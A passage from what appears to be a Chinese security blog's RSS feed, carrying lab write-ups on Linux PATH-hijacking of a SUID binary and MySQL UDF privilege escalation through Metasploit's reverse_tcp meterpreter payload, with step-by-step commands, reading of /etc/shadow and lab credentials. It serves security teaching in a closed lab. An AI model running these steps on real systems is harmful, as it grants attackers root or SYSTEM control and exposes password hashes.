+        <img src="/images/security/sec-bab1d6beb3b6.webp"
+             alt="利用 Linux SUID 特性提权：（2）修改/etc/passwd文件并成功提权 配图 16"
+             
+             loading="lazy" decoding="async" width="1398" height="817"/>
+    </a>
+</div>
+</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述实验操作，使用查看具有SUID并可执行的文件，可是具有SUID权限的cp命令通过修改/etc/passwd文件，成功添加test用户具有root权限，了解并掌握SUID权限进行提权，符合实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>使用环境变量劫持提权</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8%E7%8E%AF%E5%A2%83%E5%8F%98%E9%87%8F%E5%8A%AB%E6%8C%81%E6%8F%90%E6%9D%83/</link>
+      <pubDate>Mon, 03 Aug 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8%E7%8E%AF%E5%A2%83%E5%8F%98%E9%87%8F%E5%8A%AB%E6%8C%81%E6%8F%90%E6%9D%83/</guid>
+      <description>理解和掌握通过查看具有SUID并可执行的文件，发现具有SUID权限的在/usr/demo文件调用ps命令，通过环境变量进行劫持并成功提权。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>理解和掌握通过查看具有SUID并可执行的文件，发现具有SUID权限的在/usr/demo文件调用ps命令，通过环境变量进行劫持并成功提权。</p>
+<h2 id="知识点">【知识点】</h2><p>环境变量</p>
+<h2 id="实验原理">【实验原理】</h2><p>PATH是Linux系统中的环境变量，指定存储可执行程序的所有bin和sbin目录，通过PATH变量来响应用户执行的命令，并向shell发送请求以搜索可执行文件。有时环境变量会存在 <strong>‘.’,</strong> 这是因为程序环境变量并不是完整的路径。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Centos7 1台；防火墙 1台；Kali Linux台；</li>
+<li>交换机/路由：路由器 1台；</li>
+<li>软件：ssh、demo</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a708a900fd2a.webp">
+        <img src="/images/security/sec-a708a900fd2a.webp"
+             alt="使用环境变量劫持提权：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h2 id="实验预期">【实验预期】</h2><p>能够利用环境变量劫持的方式对目标网站服务器进行权限维持。</p>
+<h2 id="实验思路">【实验思路】</h2><p>1.查找具有SUID权限可执行的文件</p>
+<p>2.环境变量进行劫持并成功提权</p>
+<h2 id="实验步骤">【实验步骤】</h2><h4 id="1查找具有suid权限可执行的文件">1.查找具有SUID权限可执行的文件</h4><p>登录实验拓扑图左上方的【攻击机1-kali Linux】，用户名/密码：root/com.1234。右键单击虚拟机桌面空白处，在所弹出的快捷菜单中选择【Open Terminal Here】选项，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="使用环境变量劫持提权：1.查找具有SUID权限可执行的文件 配图 2"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>在已打开的终端窗口中执行下述所给命令，通过SSH方式远程连接目标服务器。202.1.10.57服务器ssh用户名为【admin】，密码为【admin@123】。如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh admin@202.1.10.57
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2e73d1a92b86.webp">
+        <img src="/images/security/sec-2e73d1a92b86.webp"
+             alt="使用环境变量劫持提权：1.查找具有SUID权限可执行的文件 配图 3"
+             
+             loading="lazy" decoding="async" width="786" height="184"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：由单元4中的子任务4.2.2实验中得知202.1.10.57服务器ssh用户名为【admin】，密码为【admin@123】。</p>
+</blockquote>
+<h4 id="3查找具有suid权限可执行的文件">（3）查找具有SUID权限可执行的文件</h4><p>使用cat命令查看/etc/shadow文件内容，发现此用户并无权限查看，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ed1030a9a997.webp">
+        <img src="/images/security/sec-ed1030a9a997.webp"
+             alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 4"
+             
+             loading="lazy" decoding="async" width="541" height="106"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：/etc/shadow 目录是用于存储用户密码信息的文件目录。</p>
+</blockquote>
+<p>输入以下命令并按回车，可当前目标服务器中除系统文件外，还有一个名为demo的文件设置了SUID权限，并且具有执行权限，可以作为重要关注点，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">find /  -perm -u=s -type f 2&gt;/dev/null
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-378e726d05c9.webp">
+        <img src="/images/security/sec-378e726d05c9.webp"
+             alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 5"
+             
+             loading="lazy" decoding="async" width="814" height="691"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：以下为find命令参数详解：</p>
+<p>-perm指定权限；</p>
+<p>-u=s指定为SUID权限；</p>
+<p>-type指定文件类型；</p>
+<p>-f表示常规文件。</p>
+</blockquote>
+<p>输入以下命令，对demo文件SUID权限进一步查询，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ls -al /usr/demo
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-12081049f2c0.webp">
+        <img src="/images/security/sec-12081049f2c0.webp"
+             alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 6"
+             
+             loading="lazy" decoding="async" width="730" height="67"/>
+    </a>
+</div>
+</p>
+<p>使用cd命令进入/usr目录，查看/usr目录的文件，发现其中两个文件分别为demo可执行程序，另一个为demo.c源代码文件。执行下述所给出的命令，执行demo程序，可发现该程序执行结果显示为系统进程列表信息，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">./demo
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6ffc9f0212fe.webp">
+        <img src="/images/security/sec-6ffc9f0212fe.webp"
+             alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 7"
+             
+             loading="lazy" decoding="async" width="1281" height="261"/>
+    </a>
+</div>
+</p>
+<p>使用cat命令查看demo执行程序源码，可以发现程序会使用system()函数调用执行系统ps命令，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8dab835be9b7.webp">
+        <img src="/images/security/sec-8dab835be9b7.webp"
+             alt="使用环境变量劫持提权：（3）查找具有SUID权限可执行的文件 配图 8"
+             
+             loading="lazy" decoding="async" width="498" height="229"/>
+    </a>
+</div>
+</p>
+<h4 id="2环境变量进行劫持并成功提权">2.环境变量进行劫持并成功提权</h4><p>输入以下命令并按回车，在/tmp目录下创建一个以ps命名的文件，内容为“/bin/bash”，并将其赋予777权限，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cd  /tmp
+</span></span><span class="line"><span class="cl">echo &#34;/bin/bash&#34; &gt;ps
+</span></span><span class="line"><span class="cl">chmod 777 ps
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a31fd66bae00.webp">
+        <img src="/images/security/sec-a31fd66bae00.webp"
+             alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 9"
+             
+             loading="lazy" decoding="async" width="628" height="91"/>
+    </a>
+</div>
+</p>
+<p>输入【echo $PATH】命令并按回车，可以发现当前系统环境变量值以“:”进行目录分割，并且优先级从左往右，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-0717f3a2c7dc.webp">
+        <img src="/images/security/sec-0717f3a2c7dc.webp"
+             alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 10"
+             
+             loading="lazy" decoding="async" width="1255" height="64"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，将新定义的ps指令文件所在的目录名称加入环境变量值的最前面，这样当ps命令被执行时，会优先前往/tmp目录中寻找具体执行语句，也就等价于ps指令的功能是执行/bin/bash语句。如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="k">export</span> <span class="n">PATH</span><span class="o">=/</span><span class="n">tmp</span><span class="p">:</span><span class="o">$</span><span class="n">PATH</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6724de93c17e.webp">
+        <img src="/images/security/sec-6724de93c17e.webp"
+             alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 11"
+             
+             loading="lazy" decoding="async" width="1318" height="123"/>
+    </a>
+</div>
+</p>
+<p>再次输入【echo $PATH】命令并按回车，查看验证修改结果，如下图所示。
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b2b78973f876.webp">
+        <img src="/images/security/sec-b2b78973f876.webp"
+             alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 12"
+             
+             loading="lazy" decoding="async" width="1318" height="123"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，目标服务器会使用root权限返回一个运行的bash，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">/usr/demo
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-9d0a99bb5798.webp">
+        <img src="/images/security/sec-9d0a99bb5798.webp"
+             alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 13"
+             
+             loading="lazy" decoding="async" width="478" height="84"/>
+    </a>
+</div>
+</p>
+<p>再次使用cat命令查看/etc/shadow文件内容，可以查看/etc/shadow文件内容，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7e5253048dd9.webp">
+        <img src="/images/security/sec-7e5253048dd9.webp"
+             alt="使用环境变量劫持提权：2.环境变量进行劫持并成功提权 配图 14"
+             
+             loading="lazy" decoding="async" width="814" height="807"/>
+    </a>
+</div>
+</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述实验操作，查看具有SUID并可执行的文件，通过环境变量进行劫持并成功提权，满足实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>MySQL UDF 提权</title>
+      <link>https://yuexuan521.github.io/zh/posts/mysql-udf%E6%8F%90%E6%9D%83/</link>
+      <pubDate>Sat, 23 May 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/mysql-udf%E6%8F%90%E6%9D%83/</guid>
+      <description>通过使用Metasploit的udfpayload模块成功上传DLL文件，并使用MYSQL调用UDF文件进行提权，了解并掌握如何使用MYSQL UDF提权原理。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过使用Meatasploit的udf_payload模块成功上传DLL文件，并使用MYSQL调用UDF文件进行提权，了解并掌握如何使用MYSQL UDF提权原理。</p>
+<h2 id="知识点">【知识点】</h2><p>UDF提权</p>
+<h2 id="实验原理">【实验原理】</h2><p><strong>UDF (user defined function)</strong>，即用户自定义函数。是通过添加新函数，对MySQL的功能进行扩充。其为mysql的一个拓展接口，可以为mysql增添一些函数。比如mysql一些函数没有，使用UDF加入一些函数进去，那么就可以在mysql中使用这个函数了。</p>
+<p>使用过MySQL的人都知道，MySQL有很多内置函数提供给使用者，包括字符串函数、数值函数、日期和时间函数等，给开发人员和使用者带来了很多方便。MySQL的内置函数虽然丰富，但毕竟不能满足所有人的需要，有时候我们需要对表中的数据进行一些处理而内置函数不能满足需要的时候，就需要对MySQL进行一些扩展，幸运的是，MySQL给使用者提供了添加新函数的机制，这种使用者自行添加的MySQL函数就称为UDF(User Define Function)。</p>
+<p><strong>UDF提权</strong>是利用MYSQL的自定义函数功能，构造特定的DLL将Mysql账号转化为系统system权限。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Kali Linux台；</li>
+<li>交换机/路由：路由器 1台；</li>
+<li>软件：Meatasploit；</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-efc93227313d.webp">
+        <img src="/images/security/sec-efc93227313d.webp"
+             alt="MySQL UDF 提权：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h2 id="实验预期">【实验预期】</h2><p>1.前期MYSQL配置信息搜集</p>
+<p>2.UDF提权利用</p>
+<h2 id="实验步骤">【实验步骤】</h2><h4 id="1前期mysql配置信息搜集">1.前期MYSQL配置信息搜集</h4><h4 id="1登录攻击机1-kali-linux">（1）登录攻击机1-kali Linux</h4><h4 id="2连接mysql">（2）连接MYSQL</h4><p>登录实验拓扑图左上方的【攻击机1-kali Linux】，用户名/密码：root/com.1234。右键单击虚拟机桌面空白处，在所弹出的快捷菜单中选择【Open Terminal Here】选项，在【攻击机1-kali Linux】中打开终端窗口，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="MySQL UDF 提权：（2）连接MYSQL 配图 2"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>在攻击机1-kali Linux终端中以下命令并按下回车，远程连接目标服务器的MYSQL数据库，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mysql -umysqluser1 -puser1mysql -h 202.1.10.34
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-047a558f6b53.webp">
+        <img src="/images/security/sec-047a558f6b53.webp"
+             alt="MySQL UDF 提权：（2）连接MYSQL 配图 3"
+             
+             loading="lazy" decoding="async" width="1135" height="358"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：已知在第四单元的子任务4.4.1通过hydra工具密码爆破得知MYSQL数据库的用户名【mysqluser1】密码为【user1mysql】。</p>
+<p>注：连接MYSQL数据库时会有些慢，需等待几分钟即可连接。</p>
+<p>以下为mysql使用参数解释：</p>
+<p>-u=指定数据库用户名</p>
+<p>-p=指定数据库密码</p>
+<p>-h=指定远程数据库主机IP</p>
+</blockquote>
+<p>输入以下命令并按回车，切换为mysql数据库，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use mysql;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-277d0f63c5ad.webp">
+        <img src="/images/security/sec-277d0f63c5ad.webp"
+             alt="MySQL UDF 提权：（2）连接MYSQL 配图 4"
+             
+             loading="lazy" decoding="async" width="979" height="204"/>
+    </a>
+</div>
+</p>
+<h4 id="3查看mysql配置信息">（3）查看MYSQL配置信息</h4><p>输入以下MYSQL查询命令并按回车，查即可看secure_file_priv的值。secure_file_priv 是用来限制 load dumpfile、into outfile、load_file() 函数在哪个目录下拥有上传或者读取文件的权限。查询结果表示secure_file_priv的值为空，可提权，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">show</span> <span class="n">global</span> <span class="n">variables</span> <span class="n">like</span> <span class="s1">&#39;secure%&#39;</span><span class="p">;</span> 
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-980127b3c99e.webp">
+        <img src="/images/security/sec-980127b3c99e.webp"
+             alt="MySQL UDF 提权：（3）查看MYSQL配置信息 配图 5"
+             
+             loading="lazy" decoding="async" width="763" height="232"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：secure_file_priv的值出现以下几种情况：</p>
+<ol>
+<li>当 secure_file_priv 的值为 NULL ，表示限制 mysqld 不允许导入|导出，此时无法提权；</li>
+<li>当<code>secure_file_priv</code>的值为 <code>/tmp/ </code>，表示限制 mysqld 的导入<code>|</code>导出只能发生在<code>/tmp/</code>目录下，此时也无法提权；</li>
+<li>当 <code>secure_file_priv </code>的值没有具体值时，表示不对 mysqld 的导入|导出做限制，此时可提权。</li>
+</ol>
+</blockquote>
+<p>输入以下MYSQL查询命令并按回车，查看plugin的值，当 plugin 的值为空时不可提权，查询结果为plugin 值为 mysql_native_password 时可通过账户连接提权，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">select Host,user,plugin from mysql.user where user = substring_index(user(),&#39;@&#39;,1);
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-29fbe302b4a0.webp">
+        <img src="/images/security/sec-29fbe302b4a0.webp"
+             alt="MySQL UDF 提权：（3）查看MYSQL配置信息 配图 6"
+             
+             loading="lazy" decoding="async" width="1378" height="214"/>
+    </a>
+</div>
+</p>
+<p>输入以下MYSQL查询命令并按回车，查看 plugin路径，查询结果为该绝对路径是<code>D:\phpstudyIIS\MySQL\lib\plugin\</code>，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">show</span> <span class="n">variables</span> <span class="n">like</span> <span class="s1">&#39;plugin%&#39;</span><span class="p">;</span>   
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-efc8782d299f.webp">
+        <img src="/images/security/sec-efc8782d299f.webp"
+             alt="MySQL UDF 提权：（3）查看MYSQL配置信息 配图 7"
+             
+             loading="lazy" decoding="async" width="793" height="226"/>
+    </a>
+</div>
+</p>
+<h3 id="2udf提权利用">2.UDF提权利用</h3><h4 id="1利用metasploit上传udf的dll文件">（1）利用Metasploit上传UDF的DLL文件</h4><p>右键桌面，弹出的菜单栏中选择【Open Terminal Here】，再次新建攻击机1-kali Linux终端，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="MySQL UDF 提权：（1）利用Metasploit上传UDF的DLL文件 配图 8"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>输入<code>msfconsole</code>命令并按下回车键，进入Metasploit控制台界面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8c5e255963cc.webp">
+        <img src="/images/security/sec-8c5e255963cc.webp"
+             alt="MySQL UDF 提权：（1）利用Metasploit上传UDF的DLL文件 配图 9"
+             
+             loading="lazy" decoding="async" width="1440" height="857"/>
+    </a>
+</div>
+</p>
+<p>使用search命令搜索<code>udf_payload</code>模块，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ced23add815a.webp">
+        <img src="/images/security/sec-ced23add815a.webp"
+             alt="MySQL UDF 提权：（1）利用Metasploit上传UDF的DLL文件 配图 10"
+             
+             loading="lazy" decoding="async" width="1440" height="290"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用use命令指定udf_payload模块，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">use</span> <span class="n">exploit</span><span class="o">/</span><span class="n">multi</span><span class="o">/</span><span class="n">mysql</span><span class="o">/</span><span class="n">mysql_udf_payload</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b98e67bcad97.webp">
+        <img src="/images/security/sec-b98e67bcad97.webp"
+             alt="MySQL UDF 提权：（1）利用Metasploit上传UDF的DLL文件 配图 11"
+             
+             loading="lazy" decoding="async" width="1045" height="97"/>
+    </a>
+</div>
+</p>
+<p>使用【options】或【show option】命令显示需填写的参数选项，本实验以【options】命令为例子输入命令并按下回车，本模块默认使用的payload为【linux/x86/meterpreter/reverse_tcp】，而本实验的目标网站是Windows系统需切换payload，如下图所示。</p>
+<p>再次使用options命令，查看是否已设置正确，本实验还需对三个选项进行设置分别为数据库的【USERNAME】、【PASSWORD】和数据库的IP地址【RHOSTS】,如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-612d05f3c2a1.webp">
+        <img src="/images/security/sec-612d05f3c2a1.webp"
+             alt="MySQL UDF 提权：（1）利用Metasploit上传UDF的DLL文件 配图 12"
+             
+             loading="lazy" decoding="async" width="1440" height="809"/>
+    </a>
+</div>
+</p>
+<p>分别输入三个以下命令并按回车，设置数据库用户名密码以及数据库IP地址，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">set</span> <span class="n">payload</span> <span class="n">windows</span><span class="o">/</span><span class="n">meterpreter</span><span class="o">/</span><span class="n">reverse_tcp</span>
+</span></span><span class="line"><span class="cl"><span class="n">set</span> <span class="n">rhosts</span> <span class="mf">202.1</span><span class="o">.</span><span class="mf">10.34</span>
+</span></span><span class="line"><span class="cl"><span class="n">set</span> <span class="n">username</span> <span class="n">mysqluser1</span>
+</span></span><span class="line"><span class="cl"><span class="n">set</span> <span class="n">password</span> <span class="n">user1mysql</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7b59e5e0645c.webp">
+        <img src="/images/security/sec-7b59e5e0645c.webp"
+             alt="MySQL UDF 提权：（1）利用Metasploit上传UDF的DLL文件 配图 13"
+             
+             loading="lazy" decoding="async" width="1294" height="268"/>
+    </a>
+</div>
+</p>
+<p>再次使用options命令，查看是否已设置正确，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7352797acd77.webp">
+        <img src="/images/security/sec-7352797acd77.webp"
+             alt="MySQL UDF 提权：（1）利用Metasploit上传UDF的DLL文件 配图 14"
+             
+             loading="lazy" decoding="async" width="1440" height="825"/>
+    </a>
+</div>
+</p>
+<p>输入<code>run</code>命令并按回车，开启模块运行，虽然并无session会话返回，但是已有udf的DLL文件上传至<code>D:/phpstudyIIS/MySQL/lib/plugin</code>该路径，上传的DLL文件名为【hTHzGbXQ.dll】（以实际上传的名称为准），如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8d82dbb606e6.webp">
+        <img src="/images/security/sec-8d82dbb606e6.webp"
+             alt="MySQL UDF 提权：（1）利用Metasploit上传UDF的DLL文件 配图 15"
+             
+             loading="lazy" decoding="async" width="1440" height="441"/>
+    </a>
+</div>
+</p>
+<h4 id="2mysql调用udf文件进行提权">（2）MYSQL调用UDF文件进行提权</h4><p>回到MYSQL的终端，输入以下命令并按回车，创建的sys_eval函数，加载【hTHzGbXQ.dll】文件，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">create function sys_eval returns string soname &#39;hTHzGbXQ.dll&#39;;
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-37707d4cb04a.webp">
+        <img src="/images/security/sec-37707d4cb04a.webp"
+             alt="MySQL UDF 提权：（2）MYSQL调用UDF文件进行提权 配图 16"
+             
+             loading="lazy" decoding="async" width="1080" height="66"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，查看创建的sys_eval函数，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">select</span> <span class="o">*</span> <span class="n">from</span> <span class="n">mysql</span><span class="o">.</span><span class="k">func</span> <span class="n">where</span> <span class="n">name</span> <span class="o">=</span> <span class="s1">&#39;sys_eval&#39;</span><span class="p">;</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c45413533bcf.webp">
+        <img src="/images/security/sec-c45413533bcf.webp"
+             alt="MySQL UDF 提权：（2）MYSQL调用UDF文件进行提权 配图 17"
+             
+             loading="lazy" decoding="async" width="918" height="217"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用sys_eval函数调用系统命令查看用户身份，查询结果为【nt authority\system】用户身份权限为system，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">select sys_eval(&#39;whoami&#39;);    
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-766541e9134f.webp">
+        <img src="/images/security/sec-766541e9134f.webp"
+             alt="MySQL UDF 提权：（2）MYSQL调用UDF文件进行提权 配图 18"
+             
+             loading="lazy" decoding="async" width="636" height="225"/>
+    </a>
+</div>
+</p>
+<h2 id="实验结论">【实验结论】</h2><p>通过上述操作，使用Meatasploit的udf_payload模块成功上传DLL文件，并使用MYSQL调用UDF文件进行提权，了解并掌握如何使用MYSQL UDF提权原理，符合实验预期。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>通过 SUID 提权</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E9%80%9A%E8%BF%87-suid-%E6%8F%90%E6%9D%83/</link>
+      <pubDate>Sun, 12 Apr 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E9%80%9A%E8%BF%87-suid-%E6%8F%90%E6%9D%83/</guid>
